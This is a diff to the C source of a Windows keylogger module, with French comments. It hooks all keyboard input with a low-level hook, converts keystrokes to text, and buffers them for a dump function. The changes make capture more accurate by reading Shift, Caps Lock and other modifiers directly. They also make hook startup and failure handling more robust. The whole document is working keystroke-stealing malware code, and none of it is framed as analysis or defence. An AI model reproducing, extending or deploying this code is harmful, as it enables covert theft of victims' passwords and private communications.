@@ -40,6 +40,7 @@
 static HANDLE  kl_thread  = NULL;   /* handle du thread de capture           */
 static DWORD   kl_tid     = 0;      /* TID du thread (pour PostThreadMessage) */
 static volatile int kl_running = 0; /* flag d'état (volatile pour visibilité inter-threads) */
+static HANDLE  kl_hook_event = NULL; /* signale la reussite/echec de SetWindowsHookExA      */
 
 /* Buffer partagé entre le thread hook et le thread principal.
  * Accès protégé par kl_lock (CRITICAL_SECTION). */
@@ -123,10 +124,14 @@ static LRESULT CALLBACK keyboard_proc(int nCode, WPARAM wParam, LPARAM lParam)
                 buf_append(tag, len);
         } else {
             /* Touche normale : conversion via ToUnicode.
-             * GetKeyboardState récupère l'état des modifiers (Shift, CapsLock)
-             * pour que ToUnicode produise la bonne casse. */
+             * GetAsyncKeyState recupere l'etat reel des modifiers depuis
+             * le thread du hook (GetKeyboardState serait vide ici). */
             BYTE kb_state[256] = {0};
-            GetKeyboardState(kb_state);
+            kb_state[VK_SHIFT]   = (GetAsyncKeyState(VK_SHIFT)   & 0x8000) ? 0x80 : 0;
+            kb_state[VK_CONTROL] = (GetAsyncKeyState(VK_CONTROL) & 0x8000) ? 0x80 : 0;
+            kb_state[VK_MENU]    = (GetAsyncKeyState(VK_MENU)    & 0x8000) ? 0x80 : 0;
+            kb_state[VK_CAPITAL] = (GetKeyState(VK_CAPITAL) & 0x0001) ? 0x01 : 0x00;
+            kb_state[VK_NUMLOCK] = (GetKeyState(VK_NUMLOCK) & 0x0001) ? 0x01 : 0x00;
             WCHAR wc[4] = {0};
             int ret = ToUnicode(kbd->vkCode, kbd->scanCode, kb_state, wc, 4, 0);
             if (ret > 0) {
@@ -168,13 +173,16 @@ static DWORD WINAPI keylog_thread(LPVOID param)
     HHOOK hook = SetWindowsHookExA(WH_KEYBOARD_LL, keyboard_proc, NULL, 0);
     if (!hook) {
         kl_running = 0;
+        if (kl_hook_event) SetEvent(kl_hook_event);
         return 1;
     }
 
-    /* Boucle de messages — GetMessage bloque jusqu'à recevoir un message.
-     * PostThreadMessage(WM_QUIT) depuis keylog_stop() fait sortir la boucle. */
+    if (kl_hook_event) SetEvent(kl_hook_event);
+
     MSG msg;
-    while (kl_running && GetMessage(&msg, NULL, 0, 0)) {
+    BOOL ret;
+    while (kl_running && (ret = GetMessage(&msg, NULL, 0, 0)) != 0) {
+        if (ret == -1) break;
         TranslateMessage(&msg);
         DispatchMessage(&msg);
     }
@@ -200,16 +208,36 @@ int keylog_start(void)
 
     InitializeCriticalSection(&kl_lock);
 
-    /* Vide le buffer avant de démarrer */
     EnterCriticalSection(&kl_lock);
     kl_buf[0] = 0;
     kl_pos    = 0;
     LeaveCriticalSection(&kl_lock);
 
+    kl_hook_event = CreateEvent(NULL, TRUE, FALSE, NULL);
+    if (!kl_hook_event) {
+        DeleteCriticalSection(&kl_lock);
+        return -1;
+    }
+
     kl_running = 1;
     kl_thread  = CreateThread(NULL, 0, keylog_thread, NULL, 0, &kl_tid);
     if (!kl_thread) {
         kl_running = 0;
+        CloseHandle(kl_hook_event);
+        kl_hook_event = NULL;
+        DeleteCriticalSection(&kl_lock);
+        return -1;
+    }
+
+    WaitForSingleObject(kl_hook_event, 3000);
+    CloseHandle(kl_hook_event);
+    kl_hook_event = NULL;
+
+    if (!kl_running) {
+        WaitForSingleObject(kl_thread, 1000);
+        CloseHandle(kl_thread);
+        kl_thread = NULL;
+        kl_tid    = 0;
         DeleteCriticalSection(&kl_lock);
         return -1;
     }
@@ -246,7 +274,7 @@ int keylog_stop(void)
  *
  * Retourne un string malloc'd que l'appelant doit free().
  * Cas de retour :
- *   - "[keylogger not running]\r\n"     si le keylogger est inactif
+ *   - "[keylog] not running\r\n"     si le keylogger est inactif
  *   - "[no keystrokes captured]\r\n"    si le buffer est vide
  *   - contenu du buffer + "\r\n"        sinon (frappes capturées)
  *
@@ -257,7 +285,7 @@ char *keylog_dump(void)
     if (!kl_running) {
         char *msg = (char *)malloc(32);
         if (msg)
-            strcpy(msg, "[keylogger not running]\r\n");
+            strcpy(msg, "[keylog] not running\r\n");
         return msg;
     }
 
